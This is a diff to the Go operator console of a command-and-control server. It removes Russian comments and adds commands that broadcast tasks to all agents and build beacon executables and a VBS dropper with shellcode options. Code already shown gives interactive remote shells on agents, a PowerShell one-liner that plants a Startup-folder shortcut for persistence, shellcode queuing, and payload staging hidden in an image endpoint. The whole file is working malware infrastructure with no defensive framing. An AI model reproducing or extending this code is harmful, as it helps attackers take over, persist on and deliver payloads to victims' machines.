@@ -8,6 +8,7 @@ import (
 	"log"
 	"net"
 	"os"
+	"os/exec"
 	"os/signal"
 	"path/filepath"
 	"strconv"
@@ -31,9 +32,9 @@ type console struct {
 	line    []rune
 	cursor  int
 
-	shellAgentID string // непустой — активная интерактивная shell-сессия
-	shellWaiting bool   // ждём завершения текущей команды (ввод заблокирован)
-	shellTail    string // хвост накопленного вывода для детекта маркер-промпта
+	shellAgentID string
+	shellWaiting bool
+	shellTail    string
 }
 
 func newConsole() *console {
@@ -47,7 +48,6 @@ func (c *console) promptStr() string {
 	return colGreen + colBold + "C2> " + colReset
 }
 
-// renderLocked перерисовывает строку приглашения. Вызывать с удержанием c.mu.
 func (c *console) renderLocked() {
 	fmt.Printf("\r\033[2K%s%s", c.promptStr(), string(c.line))
 	if n := len(c.line) - c.cursor; n > 0 {
@@ -64,8 +64,6 @@ func (c *console) renderPrompt() {
 	c.mu.Unlock()
 }
 
-// out печатает блок текста, предварительно стирая строку приглашения
-// (в raw-режиме), после чего заново рисует приглашение.
 func (c *console) out(s string) {
 	c.mu.Lock()
 	defer c.mu.Unlock()
@@ -88,16 +86,12 @@ func (c *console) Printf(format string, a ...interface{}) {
 	c.out(fmt.Sprintf(format, a...))
 }
 
-// consoleWriter направляет стандартный лог-вывод (ошибки, [result]) через
-// консоль, чтобы он не ломал строку приглашения.
 type consoleWriter struct{ c *console }
 
 func (w *consoleWriter) Write(p []byte) (int, error) {
 	w.c.out(string(p))
 	return len(p), nil
 }
-
-// ---- line editor ----
 
 func (c *console) runEditor(inputCh chan<- string) {
 	var b [1]byte
@@ -109,7 +103,7 @@ func (c *console) runEditor(inputCh chan<- string) {
 		}
 
 		switch b[0] {
-		case 0x1b: // ESC-последовательность (стрелки)
+		case 0x1b:
 			var c1 [1]byte
 			if _, err := os.Stdin.Read(c1[:]); err != nil {
 				close(inputCh)
@@ -128,7 +122,7 @@ func (c *console) runEditor(inputCh chan<- string) {
 			c.renderLocked()
 			c.mu.Unlock()
 
-		case 0x04: // Ctrl+D на пустой строке -> выход
+		case 0x04:
 			c.mu.Lock()
 			if len(c.line) == 0 {
 				fmt.Print("\r\n")
@@ -166,14 +160,14 @@ func (c *console) handleKey(b byte) (bool, string) {
 		fmt.Print("\r\n")
 		return true, line
 
-	case 0x03: // Ctrl+C — очистить строку
+	case 0x03:
 		c.line = nil
 		c.cursor = 0
 		c.histIdx = len(c.history)
 		fmt.Print("^C\r\n")
 		return false, ""
 
-	case 0x08, 0x7f: // backspace
+	case 0x08, 0x7f:
 		if c.cursor > 0 {
 			c.line = append(c.line[:c.cursor-1], c.line[c.cursor:]...)
 			c.cursor--
@@ -195,13 +189,13 @@ func (c *console) handleKey(b byte) (bool, string) {
 
 func (c *console) handleArrow(b byte) {
 	switch b {
-	case 'A': // вверх
+	case 'A':
 		if c.histIdx > 0 {
 			c.histIdx--
 			c.line = []rune(c.history[c.histIdx])
 			c.cursor = len(c.line)
 		}
-	case 'B': // вниз
+	case 'B':
 		if c.histIdx < len(c.history) {
 			c.histIdx++
 			if c.histIdx == len(c.history) {
@@ -211,18 +205,16 @@ func (c *console) handleArrow(b byte) {
 			}
 			c.cursor = len(c.line)
 		}
-	case 'C': // вправо
+	case 'C':
 		if c.cursor < len(c.line) {
 			c.cursor++
 		}
-	case 'D': // влево
+	case 'D':
 		if c.cursor > 0 {
 			c.cursor--
 		}
 	}
 }
-
-// ---- команды ----
 
 func (c *console) execute(args []string) bool {
 	switch args[0] {
@@ -240,6 +232,10 @@ func (c *console) execute(args []string) bool {
 		c.persistCmd(args)
 	case "stage":
 		c.stageCmd(args)
+	case "global":
+		c.globalCmd(args)
+	case "build":
+		c.buildCmd(args)
 	case "results":
 		c.resultsCmd(args)
 	case "clearDB":
@@ -282,6 +278,11 @@ func (c *console) printHelp() {
 	b.WriteString(line("stage cover <file>", "set cover image (JPEG/PNG)"))
 	b.WriteString(line("stage build", "rebuild the staging image now"))
 	b.WriteString(line("stage deploy <id>", "queue a stage_url task for an agent"))
+	b.WriteString(line("global add <json>", "broadcast a task to every agent (once, incl. new ones)"))
+	b.WriteString(line("global list", "list global broadcast tasks"))
+	b.WriteString(line("global clear", "clear global broadcast tasks"))
+	b.WriteString(line("build agent <host> <port>", "build beacon (agent.exe/agent.dll) with C2 host:port"))
+	b.WriteString(line("build dropper <stager|beacon> <host> <port> <payload> [shellcode]", "build script.vbs dropper"))
 	b.WriteString(line("task <id> shell start|read|stop", "shell lifecycle"))
 	b.WriteString(line("task <id> shell exec <command>", "run a command in the shell"))
 	b.WriteString(line("task <id> shellcode <file>", "queue a shellcode file"))
@@ -384,7 +385,7 @@ func (c *console) taskCmd(args []string) {
 			c.Success("shell exec queued for " + shortID(agentID))
 
 		default:
-			// обратная совместимость: task <id> shell <command> = exec
+
 			cmd := strings.Join(args[3:], " ")
 			if err := tasks.TaskAdd(agentID, map[string]any{"shell": map[string]any{"action": "exec", "data": cmd}}); err != nil {
 				c.Error("failed to queue task: " + err.Error())
@@ -458,7 +459,6 @@ func (c *console) resultsCmd(args []string) {
 	c.out(b.String())
 }
 
-// shellCmd запускает интерактивную shell-сессию для агента.
 func (c *console) shellCmd(args []string) {
 	if len(args) < 2 {
 		c.Error("usage: shell <agent_id>")
@@ -481,7 +481,6 @@ func (c *console) shellCmd(args []string) {
 	c.Info("interactive shell started for " + shortID(agentID) + " (type 'exit' to leave)")
 }
 
-// shellInput обрабатывает строку, введённую в режиме shell-сессии.
 func (c *console) shellInput(line string) {
 	if line == "exit" || line == "quit" {
 		_ = tasks.TaskAdd(c.shellAgentID, map[string]any{"shell": map[string]any{"action": "stop"}})
@@ -501,11 +500,9 @@ func (c *console) shellInput(line string) {
 	}
 	c.shellWaiting = true
 	c.shellTail = ""
-	// вывод приходит через события notify.Result
+
 }
 
-// persistCmd создаёт ярлык (.lnk) в Startup-папке текущего пользователя,
-// указывающий на заданный файл. Выполняется через powershell в шелле агента.
 func (c *console) persistCmd(args []string) {
 	if len(args) < 3 {
 		c.Error("usage: persist <agent_id> <exe_path>")
@@ -518,7 +515,6 @@ func (c *console) persistCmd(args []string) {
 	}
 	exePath := strings.Join(args[2:], " ")
 
-	// имя ярлыка = имя файла без расширения + .lnk
 	name := exePath
 	if idx := strings.LastIndex(name, "\\"); idx >= 0 {
 		name = name[idx+1:]
@@ -531,7 +527,6 @@ func (c *console) persistCmd(args []string) {
 	}
 	name += ".lnk"
 
-	// powershell-однострочник: создать ярлык в Startup и сохранить
 	ps := fmt.Sprintf(
 		"$l=[Environment]::GetFolderPath('Startup')+'\\%s';$s=(New-Object -ComObject WScript.Shell).CreateShortcut($l);$s.TargetPath='%s';$s.Save()",
 		name, exePath,
@@ -545,9 +540,6 @@ func (c *console) persistCmd(args []string) {
 	c.Success("persistence queued for " + shortID(agentID) + " -> " + name)
 }
 
-// stageCmd управляет стейджингом: задаёт payload и cover-картинку,
-// пересобирает картинку с <<PAYLOAD>>-блобом и ставит агентам задачу
-// stage_url на эндпоинт этого сервера (/img/logo.jpg).
 func (c *console) stageCmd(args []string) {
 	if len(args) < 2 {
 		c.Error("usage: stage info | payload <file> | cover <file> | build | deploy <agent_id>")
@@ -654,7 +646,6 @@ func (c *console) stageInfo() {
 	c.out(b.String())
 }
 
-// stageURL собирает URL стейджинг-эндпоинта по активному listener'у.
 func stageURL() (string, error) {
 	ls, err := db.ListenerList()
 	if err != nil {
@@ -669,7 +660,7 @@ func stageURL() (string, error) {
 	if len(candidates) == 0 {
 		return "", fmt.Errorf("no active listener — start one first")
 	}
-	// предпочитаем https
+
 	l := candidates[0]
 	for _, cand := range candidates {
 		if cand.Protocol == "https" {
@@ -684,7 +675,6 @@ func stageURL() (string, error) {
 	return fmt.Sprintf("%s://%s:%d/img/logo.jpg", scheme, l.Host, l.Port), nil
 }
 
-// copyFileTo копирует файл в destination (для stage payload/cover).
 func copyFileTo(src, dst string) error {
 	in, err := os.Open(src)
 	if err != nil {
@@ -706,6 +696,152 @@ func copyFileTo(src, dst string) error {
 		return fmt.Errorf("copy: %w", err)
 	}
 	return nil
+}
+
+func (c *console) globalCmd(args []string) {
+	if len(args) < 2 {
+		c.Error("usage: global add <json> | list | clear")
+		return
+	}
+
+	switch args[1] {
+	case "add":
+		if len(args) < 3 {
+			c.Error("usage: global add <json>")
+			return
+		}
+		jsonStr := strings.Join(args[2:], " ")
+		var obj map[string]any
+		if err := json.Unmarshal([]byte(jsonStr), &obj); err != nil {
+			c.Error("invalid json: " + err.Error())
+			return
+		}
+		raw, _ := json.Marshal(obj)
+		hash := dedupeHash(string(raw))
+		id, isNew, err := db.GlobalTaskAdd(string(raw), hash)
+		if err != nil {
+			c.Error("store error: " + err.Error())
+			return
+		}
+		if isNew {
+			c.Success(fmt.Sprintf("global task %d registered: %s", id, string(raw)))
+		} else {
+			c.Info(fmt.Sprintf("global task already registered (id %d, not duplicated)", id))
+		}
+
+	case "list":
+		gs, err := db.GlobalTaskList()
+		if err != nil {
+			c.Error("error: " + err.Error())
+			return
+		}
+		if len(gs) == 0 {
+			c.Info("no global tasks")
+			return
+		}
+		var b strings.Builder
+		for _, g := range gs {
+			b.WriteString(fmt.Sprintf("  #%d  %s\n", g.ID, g.Payload))
+		}
+		c.out(b.String())
+
+	case "clear":
+		if err := db.GlobalTaskClear(); err != nil {
+			c.Error("error: " + err.Error())
+			return
+		}
+		c.Success("global tasks cleared")
+
+	default:
+		c.Error("unknown global subcommand: " + args[1])
+	}
+}
+
+func (c *console) buildCmd(args []string) {
+	if len(args) < 4 {
+		c.Error("usage: build agent|dropper <...> <host> <port>")
+		return
+	}
+
+	switch args[1] {
+	case "agent":
+		if len(args) < 4 {
+			c.Error("usage: build agent <host> <port>")
+			return
+		}
+		host, port := args[2], args[3]
+		root, err := repoRoot()
+		if err != nil {
+			c.Error(err.Error())
+			return
+		}
+		script := filepath.Join(root, "beacon", "build_agent.py")
+		if err := runPython(script, host, port); err != nil {
+			c.Error("agent build failed: " + err.Error())
+			return
+		}
+		c.Success("agent build finished: " + filepath.Join(root, "beacon", "builds", "agents"))
+
+	case "dropper":
+		if len(args) < 6 {
+			c.Error("usage: build dropper <stager|beacon> <host> <port> <payload> [shellcode]")
+			return
+		}
+		mode, host, port, payload := args[2], args[3], args[4], args[5]
+		shellcode := len(args) >= 7 && args[6] == "shellcode"
+		root, err := repoRoot()
+		if err != nil {
+			c.Error(err.Error())
+			return
+		}
+		if !filepath.IsAbs(payload) {
+			payload = filepath.Join(root, payload)
+		}
+		script := filepath.Join(root, "loader", "dropper", "build_dropper.py")
+		pargs := []string{"--mode", mode, "--host", host, "--port", port, "--payload", payload}
+		if shellcode {
+			pargs = append(pargs, "--shellcode")
+		}
+		if err := runPython(script, pargs...); err != nil {
+			c.Error("dropper build failed: " + err.Error())
+			return
+		}
+		c.Success("dropper built: " + filepath.Join(root, "loader", "dropper", "script.vbs"))
+
+	default:
+		c.Error("unknown build target: " + args[1])
+	}
+}
+
+func repoRoot() (string, error) {
+	if env := os.Getenv("C2_ROOT"); env != "" {
+		if _, err := os.Stat(filepath.Join(env, "beacon")); err == nil {
+			return env, nil
+		}
+	}
+	dir, _ := os.Getwd()
+	for i := 0; i < 6; i++ {
+		if _, err := os.Stat(filepath.Join(dir, "beacon")); err == nil {
+			return dir, nil
+		}
+		dir = filepath.Dir(dir)
+	}
+	return "", fmt.Errorf("repo root not found (set C2_ROOT)")
+}
+
+func runPython(script string, args ...string) error {
+	if _, err := os.Stat(script); err != nil {
+		return fmt.Errorf("script not found: %s", script)
+	}
+	python := "python3"
+	if _, err := exec.LookPath("python3"); err != nil {
+		python = "python"
+	}
+	cmdArgs := append([]string{script}, args...)
+	cmd := exec.Command(python, cmdArgs...)
+	cmd.Stdout = os.Stdout
+	cmd.Stderr = os.Stderr
+	return cmd.Run()
 }
 
 func (c *console) listenerCmd(args []string) {
@@ -846,17 +982,15 @@ func (c *console) printListeners() {
 	c.out(b.String())
 }
 
-// ---- события ----
-
 func (c *console) handleEvent(ev notify.Event) {
 	switch ev.Type {
 	case "new_agent":
 		c.notifyNewAgent(ev)
 	case "result":
 		if c.shellAgentID != "" && ev.AgentID == c.shellAgentID {
-			// в shell-сессии — вывод как есть
+
 			c.out(ev.Output)
-			// детектим маркер-промпт -> команда завершена, разблокируем ввод
+
 			c.shellTail += ev.Output
 			if len(c.shellTail) > 16 {
 				c.shellTail = c.shellTail[len(c.shellTail)-16:]
@@ -865,7 +999,7 @@ func (c *console) handleEvent(ev notify.Event) {
 				c.shellWaiting = false
 			}
 		} else {
-			// обычный результат — с префиксом
+
 			c.out(colBlue + "[result] " + shortID(ev.AgentID) + ":" + colReset + "\n" + ev.Output)
 		}
 	}
@@ -898,8 +1032,6 @@ func (c *console) notifyNewAgent(ev notify.Event) {
 	c.out(b.String())
 }
 
-// ---- вспомогательное ----
-
 func pad(s string, w int) string {
 	r := []rune(s)
 	if len(r) > w {
@@ -908,7 +1040,6 @@ func pad(s string, w int) string {
 	return s + strings.Repeat(" ", w-len(r))
 }
 
-// cleanIP отбрасывает порт из строки вида "host:port" (RemoteAddr).
 func cleanIP(s string) string {
 	if host, _, err := net.SplitHostPort(s); err == nil {
 		return host
@@ -962,8 +1093,6 @@ func parseAgentInfo(info string) map[string]string {
 	return m
 }
 
-// resolveAgentID возвращает точный ID агента либо единственное совпадение по
-// префиксу (чтобы можно было указывать короткий ID из вывода `list`).
 func resolveAgentID(input string) (string, bool) {
 	if db.AgentExists(input) {
 		return input, true
@@ -984,13 +1113,9 @@ func resolveAgentID(input string) (string, bool) {
 	return "", false
 }
 
-// ---- точка входа ----
-
 func GetConsole() {
 	c := newConsole()
 
-	// Направляем стандартный лог через консоль, чтобы ошибки/[result]
-	// не ломали строку приглашения.
 	log.SetOutput(&consoleWriter{c: c})
 
 	sigChan := make(chan os.Signal, 1)
